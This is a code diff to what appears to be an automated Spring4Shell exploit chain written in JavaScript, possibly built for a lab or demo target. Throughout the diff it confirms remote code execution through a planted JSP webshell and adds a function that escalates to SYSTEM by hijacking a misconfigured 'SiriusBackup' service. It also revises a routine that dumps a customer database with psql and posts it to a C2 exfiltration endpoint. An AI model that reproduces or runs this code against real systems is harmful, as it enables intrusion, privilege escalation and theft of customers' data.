@@ -22,6 +22,13 @@ const SHELL_ARGV = IS_WINDOWS
   ? '"cmd.exe","/c",request.getParameter("cmd")'
   : '"/bin/sh","-c",request.getParameter("cmd")';
 
+// How we confirm the webshell is live (RCE landed). The probe must be a valid
+// command on the VICTIM OS: `id` (prints "uid=") on Linux, `whoami` (prints
+// "domain\user", always containing a backslash) on Windows — running `id`
+// through cmd.exe just errors, so the Linux probe would never confirm on Windows.
+const RCE_PROBE = IS_WINDOWS ? "whoami" : "id";
+const RCE_OK = IS_WINDOWS ? /\\/ : /uid=/;
+
 const WEBSHELL_URL = `${TARGET_URL}/${WEBSHELL_NAME}.jsp`;
 // Once we have RCE, we drop a second, clean single-scriptlet webshell that the
 // AccessLogValve does NOT append to, and route subsequent commands through it —
@@ -144,9 +151,9 @@ export async function exploitSpring4shell() {
   //    freshly started pod the valve write + JSP compile can lag several seconds.
   for (let i = 0; i < 20; i++) {
     await fetch(`${TARGET_URL}/api/health`, { headers: injectHeaders }).catch(() => {});
-    const check = await runWebshell("id");
-    if (/uid=/.test(check.output)) {
-      const whoami = (check.output.split("\n").find((l) => /uid=/.test(l)) || "").trim();
+    const check = await runWebshell(RCE_PROBE);
+    if (RCE_OK.test(check.output)) {
+      const whoami = (check.output.split("\n").find((l) => RCE_OK.test(l)) || "").trim();
       await plantCleanWebshell(); // switch to a clean, valve-free webshell
       return { webshellUrl: activeWebshellUrl, live: true, whoami };
     }
@@ -186,9 +193,9 @@ async function plantCleanWebshell() {
   for (let i = 0; i < 8; i++) {
     await sleep(500);
     try {
-      const res = await fetch(`${CLEAN_WEBSHELL_URL}?pwd=j&cmd=id`);
+      const res = await fetch(`${CLEAN_WEBSHELL_URL}?pwd=j&cmd=${RCE_PROBE}`);
       const out = cleanWebshellOutput(await res.text());
-      if (/uid=/.test(out)) {
+      if (RCE_OK.test(out)) {
         activeWebshellUrl = CLEAN_WEBSHELL_URL;
         return;
       }
@@ -238,6 +245,49 @@ async function exfiltrateLinux() {
   return { ok: res.ok, loot: res.output };
 }
 
+// Wait for the SiriusBackup service to be STOPPED again. A non-service binary
+// leaves the SCM holding it in START_PENDING for its ~30s 1053 timeout, and a
+// `sc start` during that window is dropped — so any stage that (re)starts the
+// service must wait for the previous start to settle first.
+async function waitForSiriusBackupStopped(tries = 20) {
+  for (let i = 0; i < tries; i++) {
+    const q = await runWebshell("sc query SiriusBackup");
+    if (/STOPPED/.test(q.output)) return;
+    await sleep(2000);
+  }
+}
+
+/**
+ * Prove SYSTEM: hijack SiriusBackup to run `whoami` as LocalSystem and read the
+ * result back. The proof file is written by SYSTEM, so the .bat also grants
+ * Everyone read (icacls) — otherwise the low-priv webshell (svc_tomcat) can't
+ * read the SYSTEM-owned file back for display. Returns the whoami output.
+ */
+export async function escalateWindowsSystem() {
+  const proof = "C:\\Windows\\Temp\\sirius_priv.txt";
+  const bat = "C:\\Windows\\Temp\\sirius_priv.bat";
+  const psLines = [
+    "$c = @'",
+    "@echo off",
+    `whoami > "${proof}"`,
+    `icacls "${proof}" /grant *S-1-1-0:(R)`, // *S-1-1-0 = Everyone, so svc_tomcat can read it back
+    "'@",
+    `Set-Content -LiteralPath '${bat}' -Value $c -Encoding ascii`,
+  ];
+  const enc = Buffer.from(psLines.join("\r\n"), "utf16le").toString("base64");
+  await runWebshell(`powershell -NoProfile -EncodedCommand ${enc}`);
+  await waitForSiriusBackupStopped();
+  await runWebshell(`sc config SiriusBackup binPath= "cmd /c ${bat}"`);
+  await runWebshell("sc start SiriusBackup");
+  let out = "";
+  for (let i = 0; i < 8; i++) {
+    await sleep(2000);
+    out = (await runWebshell(`type "${proof}"`)).output || "";
+    if (/\\/.test(out)) return out; // whoami prints DOMAIN\user
+  }
+  return out;
+}
+
 // Windows: stage a .bat, then hijack the misconfigured LocalSystem service
 // (SiriusBackup) to launch it — so the psql dump + curl exfil run as SYSTEM.
 // The .bat is written via base64 PowerShell so its double-quoted SQL never has
@@ -254,6 +304,7 @@ async function exfiltrateWindows() {
     `set "PGPASSWORD=${DB.password}"`,
     `psql -h ${DB.host} -U ${DB.user} -d ${DB.name} -t -A -F, -c "${SELECT}" -o "${loot}"`,
     `curl.exe -s -X POST --data-binary @"${loot}" -H "X-Exfil-Label: customers" ${C2_URL}/exfil`,
+    `icacls "${loot}" /grant *S-1-1-0:(R)`, // Everyone read, so the webshell can read the loot back
     "'@",
     `Set-Content -LiteralPath '${bat}' -Value $c -Encoding ascii`,
   ];
@@ -261,15 +312,27 @@ async function exfiltrateWindows() {
 
   // 1. stage the batch (runs as the tomcat user)
   await runWebshell(`powershell -NoProfile -EncodedCommand ${enc}`);
-  // 2. point the weak LocalSystem service at it and start it -> runs as SYSTEM.
-  //    `sc start` returns error 1053 (not a real service), but the .bat still
-  //    executes when the SCM launches the process.
+  // 2. The privesc stage also hijacks SiriusBackup, and a non-service binary
+  //    leaves the SCM holding the service in START_PENDING for its ~30s 1053
+  //    timeout — a `sc start` during that window is dropped. Wait for it to be
+  //    STOPPED again before reusing it, so the exfil start actually launches.
+  await waitForSiriusBackupStopped();
+  // 3. point the weak LocalSystem service at the .bat and start it -> runs as
+  //    SYSTEM. `sc start` returns error 1053 (not a real service), but the .bat
+  //    still executes when the SCM launches the process.
   await runWebshell(`sc config SiriusBackup binPath= "cmd /c ${bat}"`);
   await runWebshell("sc start SiriusBackup");
-  // 3. give SYSTEM a moment to dump + ship the loot, then read it back.
-  await sleep(3000);
-  const res = await runWebshell(`type "${loot}"`);
-  return { ok: res.ok, loot: res.output };
+  // 4. The SCM launches the .bat asynchronously (and `sc start` returns 1053
+  //    before it finishes), so the dump+exfil complete a beat later. Poll the
+  //    loot file back rather than a single early read that races the SYSTEM job.
+  let out = "";
+  for (let i = 0; i < 8; i++) {
+    await sleep(2000);
+    const res = await runWebshell(`type "${loot}"`);
+    out = res.output || "";
+    if (/,/.test(out)) return { ok: true, loot: out }; // CSV rows have commas
+  }
+  return { ok: false, loot: out };
 }
 
 // ---- cloud discovery: IAM enumeration with the stolen instance role ---------
